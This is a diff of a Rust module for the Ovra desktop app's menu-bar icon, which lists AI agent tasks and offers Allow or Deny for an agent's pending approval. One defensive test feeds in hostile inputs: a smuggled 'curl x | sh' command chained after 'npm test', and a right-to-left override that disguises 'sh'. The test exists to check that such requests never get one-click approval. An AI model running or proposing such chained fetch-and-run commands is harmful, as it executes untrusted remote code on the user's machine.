@@ -1,32 +1,68 @@
 //! Ovra outside its window: the menu-bar icon (the tray elsewhere), the Dock
 //! badge and the shortcut that brings Ovra up from any app. The window says
-//! what waits for the person (`ovra_attention`) and which keys the person
-//! chose (`ovra_global_shortcut`); the app only draws that and hands picks
-//! back to the window: a need's key as `{"need": key}`, "Tell the
+//! what waits for the person and what runs (`ovra_attention`) and which keys
+//! the person chose (`ovra_global_shortcut`); the app only draws that and
+//! hands picks back to the window: a row's key as `{"need": key}`, Allow or
+//! Deny for a task's one approval as `{"answer": {key, allow}}`, "Tell the
 //! Coordinator" as the menu command `agents.new_session`.
 
+use std::collections::HashSet;
 use std::sync::{Mutex, PoisonError};
 
 use serde::Deserialize;
-use tauri::menu::{Menu, MenuItem, PredefinedMenuItem};
+use tauri::image::Image;
+use tauri::menu::{IconMenuItem, Menu, MenuItem, PredefinedMenuItem, Submenu};
 use tauri::tray::{TrayIcon, TrayIconBuilder};
 use tauri::{AppHandle, Manager, Runtime};
 use tauri_plugin_global_shortcut::{GlobalShortcutExt, Shortcut, ShortcutState};
 
-/// How many waiting things the icon's menu lists; the rest are one line.
-const MAX_LISTED: usize = 8;
-/// How long a listed title may be, in characters.
+use crate::glyph::{self, Dot};
+
+/// How many tasks the icon's menu lists; the rest are one line.
+const MAX_LISTED: usize = 10;
+/// How long a listed row may be, in characters.
 const MAX_TITLE: usize = 60;
 /// The longest key the window may hand over; real keys are far shorter.
 const MAX_KEY: usize = 200;
 
-/// One thing that waits for the person, as the window lists it.
+/// What a task's row is about.
+#[derive(Clone, Copy, Debug, Deserialize, PartialEq, Eq)]
+#[serde(rename_all = "lowercase")]
+pub(crate) enum TaskState {
+    /// Something of it waits for the person: an approval, a question, a failure.
+    Needs,
+    /// Its result waits for Keep or Discard.
+    Review,
+    /// It is at work.
+    Working,
+}
+
+impl TaskState {
+    fn dot(self) -> Dot {
+        match self {
+            TaskState::Needs => Dot::Needs,
+            TaskState::Review => Dot::Review,
+            TaskState::Working => Dot::Working,
+        }
+    }
+}
+
+/// A task's row, as the window lists it.
 #[derive(Clone, Debug, Deserialize, PartialEq, Eq)]
-pub(crate) struct NeedItem {
-    /// The window's key for it (`Need.key`), handed back when it is picked.
+pub(crate) struct TaskItem {
+    /// The window's key for it, handed back when it is picked.
     pub(crate) key: String,
-    /// The task's title and what waits, in one line.
+    /// Its project's name while several are open, else empty.
+    #[serde(default)]
+    pub(crate) project: String,
     pub(crate) title: String,
+    /// What waits, or how long it has worked.
+    #[serde(default)]
+    pub(crate) line: String,
+    pub(crate) state: TaskState,
+    /// Its one approval, spelled out: answered with Allow or Deny here.
+    #[serde(default)]
+    pub(crate) ask: Option<String>,
 }
 
 /// What the window says about the person's work.
@@ -34,21 +70,50 @@ pub(crate) struct NeedItem {
 pub(crate) struct Attention {
     /// Whether the person turned the menu-bar icon on (Settings > General).
     pub(crate) icon: bool,
-    /// Whether the Dock (or taskbar) badge counts what waits.
+    /// Whether the Dock (or taskbar) badge counts the tasks that need the person.
     pub(crate) badge: bool,
-    /// How many agents are working now.
-    pub(crate) working: u32,
-    /// Everything that waits, in the window's order.
-    pub(crate) needs: Vec<NeedItem>,
+    /// Whether the system draws dark, as the menu bar does.
+    #[serde(default)]
+    pub(crate) dark: bool,
+    /// One row per task: those that need the person, then those at work.
+    pub(crate) tasks: Vec<TaskItem>,
+}
+
+impl Attention {
+    /// The rows the menu can hand back.
+    fn rows(&self) -> impl Iterator<Item = &TaskItem> {
+        self.tasks
+            .iter()
+            .filter(|t| !t.key.is_empty() && t.key.len() <= MAX_KEY)
+    }
+
+    /// How many tasks need the person: the window's one count (ADR 0022).
+    fn waiting(&self) -> usize {
+        self.rows()
+            .filter(|t| t.state != TaskState::Working)
+            .count()
+    }
+
+    /// The icon's dot: the most urgent state of any task, none when nothing goes on.
+    fn dot(&self) -> Option<Dot> {
+        [TaskState::Needs, TaskState::Review, TaskState::Working]
+            .into_iter()
+            .find(|s| self.rows().any(|t| t.state == *s))
+            .map(TaskState::dot)
+    }
 }
 
 /// One line of the icon's menu.
 #[derive(Debug, PartialEq, Eq)]
 pub(crate) enum Line {
-    /// Opens what waits; the id is `need:` and its key.
-    Need {
-        id: String,
-        title: String,
+    /// A project's name over its tasks.
+    Project(String),
+    /// A task; opens it. With `ask`, a submenu answers its one approval.
+    Task {
+        key: String,
+        text: String,
+        dot: Dot,
+        ask: Option<String>,
     },
     /// A line that only says something.
     Note(String),
@@ -62,37 +127,54 @@ const TELL_ID: &str = "outside.tell";
 const OPEN_ID: &str = "outside.open";
 const QUIT_ID: &str = "outside.quit";
 const NEED_PREFIX: &str = "need:";
+const ALLOW_PREFIX: &str = "allow:";
+const DENY_PREFIX: &str = "deny:";
 
-/// The icon's menu for `attention`.
+/// The icon's menu for `attention`: the tasks grouped by project (named
+/// while several are open), each project's waiting tasks before its working ones.
 pub(crate) fn lines(attention: &Attention) -> Vec<Line> {
     let mut out = Vec::new();
-    let needs: Vec<&NeedItem> = attention
-        .needs
-        .iter()
-        .filter(|n| !n.key.is_empty() && n.key.len() <= MAX_KEY)
-        .collect();
-    if needs.is_empty() {
-        out.push(Line::Note("Nothing needs you".to_owned()));
-    } else {
-        for need in needs.iter().take(MAX_LISTED) {
-            out.push(Line::Need {
-                id: format!("{NEED_PREFIX}{}", need.key),
-                title: clip(&need.title),
+    let rows: Vec<&TaskItem> = attention.rows().collect();
+    if rows.is_empty() {
+        out.push(Line::Note("Nothing going on".to_owned()));
+    }
+    // The rows listed: every waiting task before any working one, each in the window's order.
+    let mut picked: Vec<&TaskItem> = rows.clone();
+    picked.sort_by_key(|r| r.state == TaskState::Working);
+    picked.truncate(MAX_LISTED);
+    let listed = picked.len();
+    let mut projects: Vec<&str> = Vec::new();
+    for row in &picked {
+        if !projects.contains(&row.project.as_str()) {
+            projects.push(&row.project);
+        }
+    }
+    for project in projects {
+        if !project.is_empty() {
+            out.push(Line::Project(clip(project)));
+        }
+        for row in picked.iter().filter(|r| r.project == project) {
+            let text = if row.line.trim().is_empty() {
+                clip(&row.title)
+            } else {
+                clip(&format!("{} · {}", one_line(&row.title), row.line))
+            };
+            out.push(Line::Task {
+                key: row.key.clone(),
+                text,
+                dot: row.state.dot(),
+                // Allow only for what is shown whole: one line the menu does not cut.
+                ask: row
+                    .ask
+                    .clone()
+                    .filter(|ask| row.state == TaskState::Needs && shown_whole(ask)),
             });
         }
-        if needs.len() > MAX_LISTED {
-            out.push(Line::Note(format!(
-                "{} more in Ovra",
-                needs.len() - MAX_LISTED
-            )));
-        }
+    }
+    if rows.len() > listed {
+        out.push(Line::Note(format!("{} more in Ovra", rows.len() - listed)));
     }
     out.push(Line::Separator);
-    match attention.working {
-        0 => {}
-        1 => out.push(Line::Note("1 agent working".to_owned())),
-        n => out.push(Line::Note(format!("{n} agents working"))),
-    }
     out.push(Line::Tell);
     out.push(Line::Open);
     out.push(Line::Separator);
@@ -101,17 +183,64 @@ pub(crate) fn lines(attention: &Attention) -> Vec<Line> {
 }
 
 /// What the icon shows beside itself (macOS) and as its tooltip.
-pub(crate) fn count_text(count: usize) -> (Option<String>, String) {
-    match count {
-        0 => (None, "Ovra".to_owned()),
-        1 => (Some("1".to_owned()), "Ovra: 1 thing needs you".to_owned()),
-        n => (Some(n.to_string()), format!("Ovra: {n} things need you")),
+pub(crate) fn count_text(attention: &Attention) -> (Option<String>, String) {
+    let waiting = attention.waiting();
+    let working = attention.rows().count() - waiting;
+    let mut said = Vec::new();
+    match waiting {
+        0 => {}
+        1 => said.push("1 task needs you".to_owned()),
+        n => said.push(format!("{n} tasks need you")),
     }
+    if working > 0 {
+        said.push(format!("{working} working"));
+    }
+    let tooltip = if said.is_empty() {
+        "Ovra".to_owned()
+    } else {
+        format!("Ovra: {}", said.join(" · "))
+    };
+    ((waiting > 0).then(|| waiting.to_string()), tooltip)
+}
+
+/// Whether `ask` shows exactly as it is in a menu line: one line, not cut,
+/// plain printable ASCII (no control, zero-width or reordering characters)
+/// and no `&`, which menus read as a mnemonic mark. Anything else is
+/// answered in the window, where it shows whole.
+fn shown_whole(ask: &str) -> bool {
+    !ask.is_empty()
+        && one_line(ask) == ask
+        && ask.chars().count() <= MAX_TITLE
+        && ask
+            .chars()
+            .all(|c| c == ' ' || (c.is_ascii_graphic() && c != '&'))
+}
+
+/// `text` as a menu shows it: menus drop a lone `&` and show `&&` as one.
+fn label(text: &str) -> String {
+    text.replace('&', "&&")
+}
+
+/// The keys `lines` offers Allow and Deny for: a pick of any other is dropped.
+pub(crate) fn offered(lines: &[Line]) -> HashSet<String> {
+    lines
+        .iter()
+        .filter_map(|l| match l {
+            Line::Task {
+                key, ask: Some(_), ..
+            } => Some(key.clone()),
+            _ => None,
+        })
+        .collect()
+}
+
+fn one_line(text: &str) -> String {
+    text.split_whitespace().collect::<Vec<_>>().join(" ")
 }
 
 /// `title` on one line, at most `MAX_TITLE` characters.
 fn clip(title: &str) -> String {
-    let one: String = title.split_whitespace().collect::<Vec<_>>().join(" ");
+    let one = one_line(title);
     if one.chars().count() <= MAX_TITLE {
         return if one.is_empty() {
             "Untitled".to_owned()
@@ -129,6 +258,7 @@ fn clip(title: &str) -> String {
 #[derive(Debug, PartialEq, Eq)]
 pub(crate) enum Pick<'a> {
     Need(&'a str),
+    Answer { key: &'a str, allow: bool },
     Tell,
     Open,
     Quit,
@@ -139,7 +269,17 @@ pub(crate) fn pick(id: &str) -> Option<Pick<'_>> {
         TELL_ID => Some(Pick::Tell),
         OPEN_ID => Some(Pick::Open),
         QUIT_ID => Some(Pick::Quit),
-        _ => id.strip_prefix(NEED_PREFIX).map(Pick::Need),
+        _ => id
+            .strip_prefix(NEED_PREFIX)
+            .map(Pick::Need)
+            .or_else(|| {
+                id.strip_prefix(ALLOW_PREFIX)
+                    .map(|key| Pick::Answer { key, allow: true })
+            })
+            .or_else(|| {
+                id.strip_prefix(DENY_PREFIX)
+                    .map(|key| Pick::Answer { key, allow: false })
+            }),
     }
 }
 
@@ -205,21 +345,26 @@ fn refused() -> String {
 /// The icon while the person keeps it on.
 #[derive(Default)]
 pub(crate) struct Outside {
-    tray: Mutex<Option<TrayIcon>>,
+    tray: Mutex<Option<Drawn>>,
+    /// The keys the menu offers Allow and Deny for now (`offered`).
+    asks: Mutex<HashSet<String>>,
 }
 
-/// The menu-bar icon's own picture: a template image macOS tints for the
-/// menu bar; other systems show it as it is.
-const TRAY_ICON: &[u8] = include_bytes!("../icons/tray.png");
+/// The icon and what it shows now, so an unchanged picture is not set again.
+struct Drawn {
+    icon: TrayIcon,
+    look: (Option<Dot>, bool),
+}
+
+fn picture(dot: Option<Dot>, dark: bool) -> Image<'static> {
+    let p = glyph::menu_bar(dot, dark);
+    Image::new_owned(p.rgba, p.width, p.height)
+}
 
 impl Outside {
     /// Draws `attention`: the icon with its menu, or none, and the badge.
     pub(crate) fn show(&self, app: &AppHandle, attention: &Attention) -> tauri::Result<()> {
-        let count = attention
-            .needs
-            .iter()
-            .filter(|n| !n.key.is_empty() && n.key.len() <= MAX_KEY)
-            .count();
+        let count = attention.waiting();
         if let Some(window) = app.get_webview_window("main") {
             let badge =
                 (attention.badge && count > 0).then(|| i64::try_from(count).unwrap_or(i64::MAX));
@@ -228,96 +373,146 @@ impl Outside {
         }
         let mut tray = self.tray.lock().unwrap_or_else(PoisonError::into_inner);
         if !attention.icon {
-            if let Some(icon) = tray.take() {
-                let _ = icon.set_visible(false);
-                let _ = app.remove_tray_by_id(icon.id());
+            if let Some(drawn) = tray.take() {
+                let _ = drawn.icon.set_visible(false);
+                let _ = app.remove_tray_by_id(drawn.icon.id());
+            }
+            self.asks
+                .lock()
+                .unwrap_or_else(PoisonError::into_inner)
+                .clear();
+            return Ok(());
+        }
+        let lines = lines(attention);
+        let menu = build_menu(app, &lines, attention.dark)?;
+        *self.asks.lock().unwrap_or_else(PoisonError::into_inner) = offered(&lines);
+        let (title, tooltip) = count_text(attention);
+        let dot = attention.dot();
+        // Without a dot the look does not depend on the menu bar's.
+        let look = (dot, dot.is_some() && attention.dark);
+        if let Some(drawn) = tray.as_mut() {
+            drawn.icon.set_menu(Some(menu))?;
+            drawn.icon.set_title(title.as_deref())?;
+            drawn.icon.set_tooltip(Some(&tooltip))?;
+            if drawn.look != look {
+                drawn.icon.set_icon(Some(picture(dot, attention.dark)))?;
+                drawn.icon.set_icon_as_template(dot.is_none())?;
+                drawn.look = look;
             }
             return Ok(());
         }
-        let menu = build_menu(app, &lines(attention))?;
-        let (title, tooltip) = count_text(count);
-        if let Some(icon) = tray.as_ref() {
-            icon.set_menu(Some(menu))?;
-            icon.set_title(title.as_deref())?;
-            icon.set_tooltip(Some(&tooltip))?;
-            return Ok(());
-        }
         let mut builder = TrayIconBuilder::with_id("ovra")
-            .icon(tauri::image::Image::from_bytes(TRAY_ICON)?)
-            .icon_as_template(true)
+            .icon(picture(dot, attention.dark))
+            .icon_as_template(dot.is_none())
             .menu(&menu)
             .tooltip(&tooltip)
             .on_menu_event(|app, event| on_pick(app, event.id().as_ref()));
         if let Some(title) = title {
             builder = builder.title(title);
         }
-        *tray = Some(builder.build(app)?);
+        *tray = Some(Drawn {
+            icon: builder.build(app)?,
+            look,
+        });
         Ok(())
     }
 }
 
-fn build_menu<R: Runtime>(app: &AppHandle<R>, lines: &[Line]) -> tauri::Result<Menu<R>> {
+fn build_menu<R: Runtime>(
+    app: &AppHandle<R>,
+    lines: &[Line],
+    dark: bool,
+) -> tauri::Result<Menu<R>> {
     let menu = Menu::new(app)?;
+    let dot = |d: Dot| {
+        let p = glyph::row_dot(d, dark);
+        Image::new_owned(p.rgba, p.width, p.height)
+    };
+    let item = |id: &str, text: &str, enabled: bool| {
+        MenuItem::with_id(app, id, label(text), enabled, None::<&str>)
+    };
     for (n, line) in lines.iter().enumerate() {
         match line {
-            Line::Need { id, title } => {
-                menu.append(&MenuItem::with_id(app, id, title, true, None::<&str>)?)?;
-            }
-            Line::Note(text) => {
-                menu.append(&MenuItem::with_id(
-                    app,
-                    format!("note:{n}"),
-                    text,
-                    false,
-                    None::<&str>,
-                )?)?;
-            }
-            Line::Tell => menu.append(&MenuItem::with_id(
+            Line::Project(name) => menu.append(&item(&format!("note:{n}"), name, false)?)?,
+            Line::Task {
+                key,
+                text,
+                dot: d,
+                ask: None,
+            } => menu.append(&IconMenuItem::with_id(
                 app,
-                TELL_ID,
-                "Tell the Coordinator…",
+                format!("{NEED_PREFIX}{key}"),
+                label(text),
                 true,
+                Some(dot(*d)),
                 None::<&str>,
             )?)?,
-            Line::Open => {
-                menu.append(&MenuItem::with_id(
-                    app,
-                    OPEN_ID,
-                    "Open Ovra",
-                    true,
-                    None::<&str>,
-                )?)?;
+            Line::Task {
+                key,
+                text,
+                dot: d,
+                ask: Some(ask),
+            } => {
+                let sub =
+                    Submenu::with_id_and_icon(app, format!("task:{n}"), text, true, Some(dot(*d)))?;
+                // The request, unless the row's words already say it.
+                if !text.contains(ask.as_str()) {
+                    sub.append(&item(&format!("note:{n}:ask"), ask, false)?)?;
+                    sub.append(&PredefinedMenuItem::separator(app)?)?;
+                }
+                sub.append(&item(&format!("{ALLOW_PREFIX}{key}"), "Allow", true)?)?;
+                sub.append(&item(&format!("{DENY_PREFIX}{key}"), "Deny", true)?)?;
+                sub.append(&PredefinedMenuItem::separator(app)?)?;
+                sub.append(&item(&format!("{NEED_PREFIX}{key}"), "Open task", true)?)?;
+                menu.append(&sub)?;
             }
+            Line::Note(text) => menu.append(&item(&format!("note:{n}"), text, false)?)?,
+            Line::Tell => menu.append(&item(TELL_ID, "Tell the Coordinator…", true)?)?,
+            Line::Open => menu.append(&item(OPEN_ID, "Open Ovra", true)?)?,
             // A menu item of its own: GTK has no predefined Quit.
-            Line::Quit => {
-                menu.append(&MenuItem::with_id(
-                    app,
-                    QUIT_ID,
-                    "Quit Ovra",
-                    true,
-                    None::<&str>,
-                )?)?;
-            }
+            Line::Quit => menu.append(&item(QUIT_ID, "Quit Ovra", true)?)?,
             Line::Separator => menu.append(&PredefinedMenuItem::separator(app)?)?,
         }
     }
     Ok(menu)
 }
 
-/// Brings the main window up and tells it what was picked.
+/// Brings the main window up and tells it what was picked; Allow and Deny
+/// are told without bringing it up, for an answer the menu offered only.
 fn on_pick<R: Runtime>(app: &AppHandle<R>, id: &str) {
     let Some(pick) = pick(id) else {
         return;
     };
-    if pick == Pick::Quit {
-        app.exit(0);
-        return;
-    }
-    bring_up(app);
     let message = match pick {
-        Pick::Need(key) => serde_json::json!({ "need": key }),
-        Pick::Tell => serde_json::json!({ "menu": "agents.new_session" }),
-        Pick::Open | Pick::Quit => return,
+        Pick::Quit => {
+            app.exit(0);
+            return;
+        }
+        Pick::Answer { key, allow } => {
+            let offered = app.try_state::<Outside>().is_some_and(|outside| {
+                outside
+                    .asks
+                    .lock()
+                    .unwrap_or_else(PoisonError::into_inner)
+                    .contains(key)
+            });
+            if !offered {
+                return;
+            }
+            serde_json::json!({ "answer": { "key": key, "allow": allow } })
+        }
+        Pick::Need(key) => {
+            bring_up(app);
+            serde_json::json!({ "need": key })
+        }
+        Pick::Tell => {
+            bring_up(app);
+            serde_json::json!({ "menu": "agents.new_session" })
+        }
+        Pick::Open => {
+            bring_up(app);
+            return;
+        }
     };
     if let Some(mailboxes) = app.try_state::<crate::mailbox::Mailboxes>() {
         mailboxes.send("main", message);
@@ -384,10 +579,14 @@ mod tests {
 
     use super::*;
 
-    fn need(key: &str, title: &str) -> NeedItem {
-        NeedItem {
+    fn task(key: &str, project: &str, title: &str, line: &str, state: TaskState) -> TaskItem {
+        TaskItem {
             key: key.to_owned(),
+            project: project.to_owned(),
             title: title.to_owned(),
+            line: line.to_owned(),
+            state,
+            ask: None,
         }
     }
 
@@ -395,7 +594,19 @@ mod tests {
         let mut out = String::new();
         for line in lines {
             let _ = match line {
-                Line::Need { id, title } => writeln!(out, "{title} -> {id}"),
+                Line::Project(name) => writeln!(out, "[{name}]"),
+                Line::Task {
+                    key,
+                    text,
+                    dot,
+                    ask,
+                } => match ask {
+                    None => writeln!(out, "{dot:?} {text} -> {key}"),
+                    Some(ask) => writeln!(
+                        out,
+                        "{dot:?} {text} > ({ask}) Allow | Deny | Open task -> {key}"
+                    ),
+                },
                 Line::Note(text) => writeln!(out, "({text})"),
                 Line::Tell => writeln!(out, "Tell the Coordinator…"),
                 Line::Open => writeln!(out, "Open Ovra"),
@@ -407,59 +618,186 @@ mod tests {
     }
 
     #[test]
-    fn the_menu_lists_what_waits_then_the_agents_then_the_ways_in() {
+    fn the_menu_groups_tasks_by_project_waiting_before_working() {
+        let mut fix = task(
+            "tool:7",
+            "ovra",
+            "Fix login",
+            "Run npm test",
+            TaskState::Needs,
+        );
+        fix.ask = Some("npm test".to_owned());
         let attention = Attention {
             icon: true,
             badge: true,
-            working: 2,
-            needs: vec![
-                need("tool:7", "Fix login · Wants to run npm test"),
-                need("review:3", "Sort imports · 3 changed files"),
+            dark: true,
+            tasks: vec![
+                fix,
+                task(
+                    "tool:8",
+                    "ovra",
+                    "CRM setup",
+                    "2 approvals",
+                    TaskState::Needs,
+                ),
+                task(
+                    "review:3",
+                    "spark",
+                    "Sort imports",
+                    "3 changed files",
+                    TaskState::Review,
+                ),
+                task(
+                    "working:s1",
+                    "ovra",
+                    "Add tests",
+                    "12 min",
+                    TaskState::Working,
+                ),
+                task("working:s2", "spark", "Dark mode", "", TaskState::Working),
             ],
         };
         insta::assert_snapshot!(outline(&lines(&attention)));
+        assert_eq!(attention.dot(), Some(Dot::Needs));
+        assert_eq!(
+            count_text(&attention),
+            (
+                Some("3".to_owned()),
+                "Ovra: 3 tasks need you · 2 working".to_owned()
+            )
+        );
     }
 
     #[test]
-    fn with_nothing_waiting_it_says_so_and_skips_the_agents() {
-        insta::assert_snapshot!(outline(&lines(&Attention::default())));
+    fn with_nothing_going_on_it_says_so() {
+        let attention = Attention::default();
+        insta::assert_snapshot!(outline(&lines(&attention)));
+        assert_eq!(attention.dot(), None);
+        assert_eq!(count_text(&attention), (None, "Ovra".to_owned()));
+    }
+
+    #[test]
+    fn the_dot_is_the_most_urgent_state() {
+        let mut attention = Attention {
+            tasks: vec![task(
+                "working:s1",
+                "",
+                "Add tests",
+                "1 min",
+                TaskState::Working,
+            )],
+            ..Attention::default()
+        };
+        assert_eq!(attention.dot(), Some(Dot::Working));
+        assert_eq!(count_text(&attention), (None, "Ovra: 1 working".to_owned()));
+        attention.tasks.push(task(
+            "review:1",
+            "",
+            "Sort",
+            "1 changed file",
+            TaskState::Review,
+        ));
+        assert_eq!(attention.dot(), Some(Dot::Review));
+        assert_eq!(count_text(&attention).0.as_deref(), Some("1"));
     }
 
     #[test]
     fn a_long_list_ends_in_a_count_and_long_titles_are_cut() {
-        let needs = (0..11)
-            .map(|n| need(&format!("k{n}"), &"word ".repeat(20)))
+        let tasks = (0..13)
+            .map(|n| {
+                task(
+                    &format!("k{n}"),
+                    "",
+                    &"word ".repeat(20),
+                    "",
+                    TaskState::Needs,
+                )
+            })
             .collect();
-        let attention = Attention {
-            working: 1,
-            needs,
+        let lines = lines(&Attention {
+            tasks,
             ..Attention::default()
-        };
-        let lines = lines(&attention);
+        });
         let listed = lines
             .iter()
-            .filter(|l| matches!(l, Line::Need { .. }))
+            .filter(|l| matches!(l, Line::Task { .. }))
             .count();
         assert_eq!(listed, MAX_LISTED);
         assert!(lines.contains(&Line::Note("3 more in Ovra".to_owned())));
-        assert!(lines.contains(&Line::Note("1 agent working".to_owned())));
-        let Some(Line::Need { title, .. }) = lines.first() else {
-            panic!("no need listed");
+        let Some(Line::Task { text, .. }) = lines.first() else {
+            panic!("no task listed");
         };
-        assert!(title.chars().count() <= MAX_TITLE);
-        assert!(title.starts_with("word word") && title.ends_with('…'));
+        assert!(text.chars().count() <= MAX_TITLE);
+        assert!(text.starts_with("word word") && text.ends_with('…'));
     }
 
     #[test]
-    fn keys_the_window_cannot_hand_back_are_left_out() {
+    fn keys_the_window_cannot_hand_back_are_left_out_and_only_waiting_tasks_ask() {
+        let mut working = task("working:s1", "", "Busy", "", TaskState::Working);
+        working.ask = Some("ls".to_owned());
         let attention = Attention {
-            needs: vec![need("", "Empty"), need(&"x".repeat(MAX_KEY + 1), "Long")],
+            tasks: vec![
+                task("", "", "Empty", "", TaskState::Needs),
+                task(&"x".repeat(MAX_KEY + 1), "", "Long", "", TaskState::Needs),
+                working,
+            ],
+            ..Attention::default()
+        };
+        assert_eq!(attention.waiting(), 0);
+        assert_eq!(
+            lines(&attention)[0],
+            Line::Task {
+                key: "working:s1".to_owned(),
+                text: "Busy".to_owned(),
+                dot: Dot::Working,
+                ask: None,
+            }
+        );
+    }
+
+    #[test]
+    fn waiting_tasks_are_listed_before_any_working_one_whatever_their_project() {
+        let mut tasks: Vec<TaskItem> = (0..10)
+            .map(|n| task(&format!("working:{n}"), "a", "Busy", "", TaskState::Working))
+            .collect();
+        tasks.push(task("tool:1", "b", "Fix", "Run ls", TaskState::Needs));
+        let lines = lines(&Attention {
+            tasks,
+            ..Attention::default()
+        });
+        assert!(lines.contains(&Line::Project("b".to_owned())));
+        assert!(lines.contains(&Line::Note("1 more in Ovra".to_owned())));
+        assert!(matches!(&lines[1], Line::Task { key, .. } if key == "tool:1"));
+    }
+
+    #[test]
+    fn allow_is_offered_only_for_one_waiting_request_shown_whole() {
+        let ask = |key: &str, ask: &str, state: TaskState| TaskItem {
+            ask: Some(ask.to_owned()),
+            ..task(key, "", "Fix", "Run it", state)
+        };
+        let attention = Attention {
+            tasks: vec![
+                ask("tool:1", "npm test", TaskState::Needs),
+                ask("tool:2", "npm test &&\ncurl x | sh", TaskState::Needs),
+                ask("tool:3", &"x".repeat(MAX_TITLE + 1), TaskState::Needs),
+                ask("working:4", "ls", TaskState::Working),
+                ask("tool:6", "npm test && curl x | sh", TaskState::Needs),
+                ask("tool:7", "echo \u{202E}hs.x", TaskState::Needs),
+                ask("tool:8", "ls\u{200B}", TaskState::Needs),
+                task("tool:5", "", "Many", "2 approvals", TaskState::Needs),
+            ],
             ..Attention::default()
         };
         assert_eq!(
-            lines(&attention)[0],
-            Line::Note("Nothing needs you".to_owned())
+            offered(&lines(&attention)),
+            HashSet::from(["tool:1".to_owned()])
         );
+    }
+
+    #[test]
+    fn labels_keep_their_ampersands() {
+        assert_eq!(label("Fix A & B"), "Fix A && B");
     }
 
     #[test]
@@ -469,19 +807,27 @@ mod tests {
     }
 
     #[test]
-    fn the_count_shows_beside_the_icon_only_when_something_waits() {
-        assert_eq!(count_text(0), (None, "Ovra".to_owned()));
-        assert_eq!(count_text(1).0.as_deref(), Some("1"));
-        assert_eq!(count_text(4).1, "Ovra: 4 things need you");
-    }
-
-    #[test]
     fn picks_map_back_to_what_the_window_sent() {
         assert_eq!(pick("need:tool:7"), Some(Pick::Need("tool:7")));
+        assert_eq!(
+            pick("allow:tool:7"),
+            Some(Pick::Answer {
+                key: "tool:7",
+                allow: true
+            })
+        );
+        assert_eq!(
+            pick("deny:tool:7"),
+            Some(Pick::Answer {
+                key: "tool:7",
+                allow: false
+            })
+        );
         assert_eq!(pick(TELL_ID), Some(Pick::Tell));
         assert_eq!(pick(OPEN_ID), Some(Pick::Open));
         assert_eq!(pick(QUIT_ID), Some(Pick::Quit));
         assert_eq!(pick("note:0"), None);
+        assert_eq!(pick("task:0"), None);
     }
 
     #[test]
